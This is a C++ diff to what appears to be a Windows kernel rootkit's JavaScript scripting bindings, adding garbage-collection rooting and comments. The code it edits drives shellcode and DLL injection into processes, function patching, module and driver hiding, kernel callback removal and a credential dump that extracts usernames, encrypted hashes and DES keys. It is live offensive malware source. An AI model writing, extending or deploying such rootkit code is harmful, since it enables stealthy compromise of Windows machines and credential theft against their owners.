@@ -75,35 +75,45 @@ namespace {
 		return true;
 	}
 
+	/*
+	 * Description: Copies a typed array into a bounded kernel buffer while rooting the array.
+	 * Parameters: ctx - JavaScript context; object - argument object; name - property name;
+	 *             bytes and length - copied result; optional - allow a missing or empty array.
+	 * Returns: Whether the property was valid and copied.
+	 */
 	bool GetBytes(JSContext* ctx, JSValue object, const char* name,
 		MemoryAllocator<PUCHAR>& bytes, ULONG& length, bool optional = false) {
-		JSValue array = JS_GetPropertyStr(ctx, object, name);
-		if (optional && JS_IsUndefined(array)) {
+		JSGCRef arrayRef{};
+		JSValue* array = JS_PushGCRef(ctx, &arrayRef);
+		*array = JS_GetPropertyStr(ctx, object, name);
+		bool valid = false;
+		if (optional && JS_IsUndefined(*array)) {
 			length = 0;
-			return true;
+			valid = true;
 		}
-		if (JS_IsException(array) || JS_GetClassID(ctx, array) != JS_CLASS_UINT8_ARRAY)
-			return false;
-		JSValue size = JS_GetPropertyStr(ctx, array, "length");
-		double number = 0;
-		uint32_t converted = 0;
-		if (JS_IsException(size) || JS_ToNumber(ctx, &number, size) ||
-			JS_ToUint32(ctx, &converted, size) || number != static_cast<double>(converted) ||
-			converted > MAX_SCRIPT_BINARY || (!optional && converted == 0))
-			return false;
-		length = converted;
-		if (!length)
-			return true;
-		if (!bytes.Alloc(length))
-			return false;
-		for (ULONG i = 0; i < length; ++i) {
-			JSValue item = JS_GetPropertyUint32(ctx, array, i);
-			uint32_t byte = 0;
-			if (JS_IsException(item) || !JS_IsNumber(ctx, item) || JS_ToUint32(ctx, &byte, item) || byte > 0xFF)
-				return false;
-			bytes.Get()[i] = static_cast<UCHAR>(byte);
+		else if (!JS_IsException(*array) && JS_GetClassID(ctx, *array) == JS_CLASS_UINT8_ARRAY) {
+			JSValue size = JS_GetPropertyStr(ctx, *array, "length");
+			double number = 0;
+			if (!JS_IsException(size) && !JS_ToNumber(ctx, &number, size) &&
+				number >= 0 && number <= MAX_SCRIPT_BINARY &&
+				(optional || number != 0) &&
+				number == static_cast<double>(static_cast<ULONG>(number))) {
+				const ULONG converted = static_cast<ULONG>(number);
+				length = converted;
+				valid = !length || bytes.Alloc(length);
+				for (ULONG i = 0; i < length && valid; ++i) {
+					JSValue item = JS_GetPropertyUint32(ctx, *array, i);
+					uint32_t byte = 0;
+					if (JS_IsException(item) || !JS_IsNumber(ctx, item) ||
+						JS_ToUint32(ctx, &byte, item) || byte > 0xFF)
+						valid = false;
+					else
+						bytes.Get()[i] = static_cast<UCHAR>(byte);
+				}
+			}
 		}
-		return true;
+		JS_PopGCRef(ctx, &arrayRef);
+		return valid;
 	}
 
 	bool GetKernelAddress(JSContext* ctx, JSValue object, const char* name, ULONG64& address) {
@@ -138,7 +148,13 @@ namespace {
 		return JS_TRUE;
 	}
 
-	bool PutHex(JSContext* ctx, JSValue object, const char* name, const void* data, SIZE_T length) {
+	/*
+	 * Description: Adds a hexadecimal string to a rooted JavaScript object.
+	 * Parameters: ctx - JavaScript context; object - rooted destination; name - property name;
+	 *             data and length - bytes to encode.
+	 * Returns: Whether the property was set without a JavaScript exception.
+	 */
+	bool PutHex(JSContext* ctx, JSValue* object, const char* name, const void* data, SIZE_T length) {
 		constexpr CHAR digits[] = "0123456789abcdef";
 		if (length > MAX_SCRIPT_BINARY)
 			return false;
@@ -151,7 +167,7 @@ namespace {
 			hex.Get()[i * 2 + 1] = digits[value & 0xF];
 		}
 		const JSValue string = JS_NewStringLen(ctx, length ? hex.Get() : "", length * 2);
-		return !JS_IsException(string) && !JS_IsException(JS_SetPropertyStr(ctx, object, name, string));
+		return !JS_IsException(string) && !JS_IsException(JS_SetPropertyStr(ctx, *object, name, string));
 	}
 
 	JSValue DumpCredentials(JSContext* ctx) {
@@ -188,8 +204,8 @@ namespace {
 		JSValue* array = JS_PushGCRef(ctx, &arrayRef);
 		*array = JS_NewArray(ctx, static_cast<int>(blob->Count));
 		bool valid = !JS_IsException(*object) && !JS_IsException(*array) &&
-			PutHex(ctx, *object, "desKeyHex", data.Get() + blob->DesKeyOffset, blob->DesKeySize) &&
-			PutHex(ctx, *object, "ivHex", data.Get() + blob->IvOffset, blob->IvSize);
+			PutHex(ctx, object, "desKeyHex", data.Get() + blob->DesKeyOffset, blob->DesKeySize) &&
+			PutHex(ctx, object, "ivHex", data.Get() + blob->IvOffset, blob->IvSize);
 		for (ULONG index = 0; index < blob->Count && valid; ++index) {
 			const auto& entry = blob->Credentials[index];
 			if (entry.UsernameOffset > request.Required || entry.UsernameSize > request.Required - entry.UsernameOffset ||
@@ -202,9 +218,9 @@ namespace {
 			JSValue* item = JS_PushGCRef(ctx, &itemRef);
 			*item = JS_NewObject(ctx);
 			valid = !JS_IsException(*item) &&
-				PutHex(ctx, *item, "usernameUtf16Hex", data.Get() + entry.UsernameOffset, entry.UsernameSize) &&
-				PutHex(ctx, *item, "domainUtf16Hex", data.Get() + entry.DomainOffset, entry.DomainSize) &&
-				PutHex(ctx, *item, "encryptedHashHex", data.Get() + entry.EncryptedHashOffset, entry.EncryptedHashSize) &&
+				PutHex(ctx, item, "usernameUtf16Hex", data.Get() + entry.UsernameOffset, entry.UsernameSize) &&
+				PutHex(ctx, item, "domainUtf16Hex", data.Get() + entry.DomainOffset, entry.DomainSize) &&
+				PutHex(ctx, item, "encryptedHashHex", data.Get() + entry.EncryptedHashOffset, entry.EncryptedHashSize) &&
 				!JS_IsException(JS_SetPropertyUint32(ctx, *array, index, *item));
 			JS_PopGCRef(ctx, &itemRef);
 		}
@@ -216,8 +232,14 @@ namespace {
 	}
 }
 
+/*
+ * Description: Dispatches extended JavaScript methods using a GC-updated argument slot.
+ * Parameters: ctx - JavaScript context; device - driver device; method - requested method;
+ *             argument - rooted JavaScript argument slot.
+ * Returns: The method result or a JavaScript exception.
+ */
 JSValue ScriptBindingsExtended(JSContext* ctx, PDEVICE_OBJECT device,
-	MquickjsNidhoggMethod method, JSValue argument) {
+	MquickjsNidhoggMethod method, const JSValue* argument) {
 	if (method != MQUICKJS_NIDHOGG_PATCH_MODULE &&
 		method != MQUICKJS_NIDHOGG_INJECT_SHELLCODE &&
 		method != MQUICKJS_NIDHOGG_INJECT_DLL &&
@@ -227,6 +249,8 @@ JSValue ScriptBindingsExtended(JSContext* ctx, PDEVICE_OBJECT device,
 		method != MQUICKJS_NIDHOGG_REMOVE_RESTORE_CALLBACK &&
 		method != MQUICKJS_NIDHOGG_EXEC_NOF)
 		return JS_UNDEFINED;
+	if (!argument)
+		return JS_ThrowTypeError(ctx, "missing Nidhogg method argument");
 	if (ScriptDeadlineExceeded())
 		return JS_ThrowInternalError(ctx, "script deadline exceeded");
 	if (!NidhoggMemoryHandler || !NidhoggAntiAnalysisHandler)
@@ -236,10 +260,10 @@ JSValue ScriptBindingsExtended(JSContext* ctx, PDEVICE_OBJECT device,
 		NofPatchModuleRequest patch{ {sizeof(patch), NIDHOGG_NOF_API_VERSION} };
 		MemoryAllocator<PUCHAR> bytes;
 		ULONG length = 0;
-		if (!Features.FunctionPatching || !GetNumber(ctx, argument, "pid", patch.Pid) ||
-			!GetWide(ctx, argument, "moduleName", patch.ModuleName, MAX_PATH) ||
-			!GetAnsi(ctx, argument, "functionName", patch.FunctionName, MAX_PATH) ||
-			!GetBytes(ctx, argument, "patch", bytes, length))
+		if (!Features.FunctionPatching || !GetNumber(ctx, *argument, "pid", patch.Pid) ||
+			!GetWide(ctx, *argument, "moduleName", patch.ModuleName, MAX_PATH) ||
+			!GetAnsi(ctx, *argument, "functionName", patch.FunctionName, MAX_PATH) ||
+			!GetBytes(ctx, *argument, "patch", bytes, length))
 			return JS_ThrowTypeError(ctx, "invalid patchModule arguments or unavailable feature");
 		patch.Patch = bytes.Get();
 		patch.PatchLength = length;
@@ -248,9 +272,9 @@ JSValue ScriptBindingsExtended(JSContext* ctx, PDEVICE_OBJECT device,
 	case MQUICKJS_NIDHOGG_INJECT_DLL: {
 		NofInjectDllRequest info{ {sizeof(info), NIDHOGG_NOF_API_VERSION} };
 		ULONG type = 0;
-		if (!GetNumber(ctx, argument, "pid", info.Pid) ||
-			!GetNumber(ctx, argument, "type", type) || type > 1 ||
-			!GetAnsi(ctx, argument, "dllPath", info.DllPath, MAX_PATH_COPY))
+		if (!GetNumber(ctx, *argument, "pid", info.Pid) ||
+			!GetNumber(ctx, *argument, "type", type) || type > 1 ||
+			!GetAnsi(ctx, *argument, "dllPath", info.DllPath, MAX_PATH_COPY))
 			return JS_ThrowTypeError(ctx, "invalid injectDll arguments");
 		info.Type = type;
 		if (type == static_cast<ULONG>(InjectionType::APCInjection) && !Features.ApcInjection)
@@ -260,9 +284,9 @@ JSValue ScriptBindingsExtended(JSContext* ctx, PDEVICE_OBJECT device,
 	case MQUICKJS_NIDHOGG_HIDE_RESTORE_MODULE: {
 		NofHideRestoreModuleRequest info{ {sizeof(info), NIDHOGG_NOF_API_VERSION} };
 		bool hide = false;
-		if (!Features.ModuleHiding || !GetNumber(ctx, argument, "pid", info.Pid) ||
-			!GetBool(ctx, argument, "enabled", hide) ||
-			!GetWide(ctx, argument, "moduleName", info.ModuleName, MAX_PATH))
+		if (!Features.ModuleHiding || !GetNumber(ctx, *argument, "pid", info.Pid) ||
+			!GetBool(ctx, *argument, "enabled", hide) ||
+			!GetWide(ctx, *argument, "moduleName", info.ModuleName, MAX_PATH))
 			return JS_ThrowTypeError(ctx, "invalid hideRestoreModule arguments or unavailable feature");
 		info.Enabled = hide;
 		return Result(ctx, NofHideRestoreModule(&info));
@@ -270,8 +294,8 @@ JSValue ScriptBindingsExtended(JSContext* ctx, PDEVICE_OBJECT device,
 	case MQUICKJS_NIDHOGG_HIDE_UNHIDE_DRIVER: {
 		NofHideUnhideDriverRequest request{ {sizeof(request), NIDHOGG_NOF_API_VERSION} };
 		bool hide = false;
-		if (!GetBool(ctx, argument, "enabled", hide) ||
-			!GetWide(ctx, argument, "driverName", request.DriverName, MAX_PATH))
+		if (!GetBool(ctx, *argument, "enabled", hide) ||
+			!GetWide(ctx, *argument, "driverName", request.DriverName, MAX_PATH))
 			return JS_ThrowTypeError(ctx, "invalid hideUnhideDriver arguments");
 		request.Enabled = hide;
 		return Result(ctx, NofHideUnhideDriver(&request));
@@ -280,9 +304,9 @@ JSValue ScriptBindingsExtended(JSContext* ctx, PDEVICE_OBJECT device,
 		NofRemoveRestoreCallbackRequest info{ {sizeof(info), NIDHOGG_NOF_API_VERSION} };
 		ULONG type = 0;
 		bool remove = false;
-		if (!GetNumber(ctx, argument, "type", type) || type > CmRegistryType ||
-			!GetBool(ctx, argument, "remove", remove) ||
-			!GetKernelAddress(ctx, argument, "callbackAddress", info.CallbackAddress))
+		if (!GetNumber(ctx, *argument, "type", type) || type > CmRegistryType ||
+			!GetBool(ctx, *argument, "remove", remove) ||
+			!GetKernelAddress(ctx, *argument, "callbackAddress", info.CallbackAddress))
 			return JS_ThrowTypeError(ctx, "invalid removeRestoreCallback arguments");
 		info.Type = type;
 		info.Remove = remove;
@@ -292,13 +316,13 @@ JSValue ScriptBindingsExtended(JSContext* ctx, PDEVICE_OBJECT device,
 		NofInjectShellcodeRequest info{ {sizeof(info), NIDHOGG_NOF_API_VERSION} };
 		MemoryAllocator<PUCHAR> bytes;
 		ULONG length = 0, type = 0;
-		if (!JS_IsUndefined(JS_GetPropertyStr(ctx, argument, "parameter1")) ||
-			!JS_IsUndefined(JS_GetPropertyStr(ctx, argument, "parameter2")) ||
-			!JS_IsUndefined(JS_GetPropertyStr(ctx, argument, "parameter3")))
+		if (!JS_IsUndefined(JS_GetPropertyStr(ctx, *argument, "parameter1")) ||
+			!JS_IsUndefined(JS_GetPropertyStr(ctx, *argument, "parameter2")) ||
+			!JS_IsUndefined(JS_GetPropertyStr(ctx, *argument, "parameter3")))
 			return JS_ThrowTypeError(ctx, "shellcode parameters are unavailable");
-		if (!GetNumber(ctx, argument, "pid", info.Pid) ||
-			!GetNumber(ctx, argument, "type", type) || type > 1 ||
-			!GetBytes(ctx, argument, "shellcode", bytes, length))
+		if (!GetNumber(ctx, *argument, "pid", info.Pid) ||
+			!GetNumber(ctx, *argument, "type", type) || type > 1 ||
+			!GetBytes(ctx, *argument, "shellcode", bytes, length))
 			return JS_ThrowTypeError(ctx, "invalid injectShellcode arguments");
 		if (type == static_cast<ULONG>(InjectionType::APCInjection) && !Features.ApcInjection)
 			return JS_ThrowInternalError(ctx, "APC injection feature unavailable");
@@ -315,9 +339,9 @@ JSValue ScriptBindingsExtended(JSContext* ctx, PDEVICE_OBJECT device,
 		MemoryAllocator<PUCHAR> parameter;
 		ULONG dataLength = 0, parameterLength = 0;
 		if (!Features.NofExecution ||
-			!GetAnsi(ctx, argument, "entryName", info.EntryName, MAX_PATH_COPY) ||
-			!GetBytes(ctx, argument, "data", data, dataLength) ||
-			!GetBytes(ctx, argument, "parameter", parameter, parameterLength, true))
+			!GetAnsi(ctx, *argument, "entryName", info.EntryName, MAX_PATH_COPY) ||
+			!GetBytes(ctx, *argument, "data", data, dataLength) ||
+			!GetBytes(ctx, *argument, "parameter", parameter, parameterLength, true))
 			return JS_ThrowTypeError(ctx, "invalid execNof arguments or unavailable feature");
 		if (dataLength < sizeof(COFF_FILE_HEADER))
 			return JS_ThrowTypeError(ctx, "NOF data is too short");
